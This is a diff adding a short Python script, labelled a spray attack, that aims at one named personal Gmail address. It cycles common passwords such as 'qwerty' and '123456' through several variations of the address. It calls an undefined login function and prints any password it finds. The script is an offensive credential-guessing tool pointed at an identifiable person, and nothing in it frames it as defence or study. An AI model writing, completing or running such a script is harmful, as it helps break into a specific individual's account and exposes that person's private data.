@@ -1,0 +1,35 @@
+#!/usr/bin/env python3
+"""
+Spray Attack Example for shuaiblawal550@gmail.com
+"""
+
+def spray_attack(username, password_list=['qwerty', 'password123', 'admin', '123456']):
+    """Try common passwords with username variations"""
+    
+    # Username variations that might work
+    variations = [
+        username,
+        username.replace('shuaib', 'shaib'),
+        username.replace('lawal550', 'lawa'),
+        f"{username.split('@')[0]}2023",
+    ]
+    
+    for pwd in password_list:
+        print(f"Trying: {pwd}")
+        
+        # Try with each variation
+        for var in variations:
+            if attempt_login(var, pwd):
+                return pwd
+    
+    return None
+
+if __name__ == "__main__":
+    username = "shuaiblawal550@gmail.com"
+    
+    result = spray_attack(username)
+    
+    if result:
+        print(f"[SUCCESS] Found password: {result}")
+    else:
+        print("Password not found.")
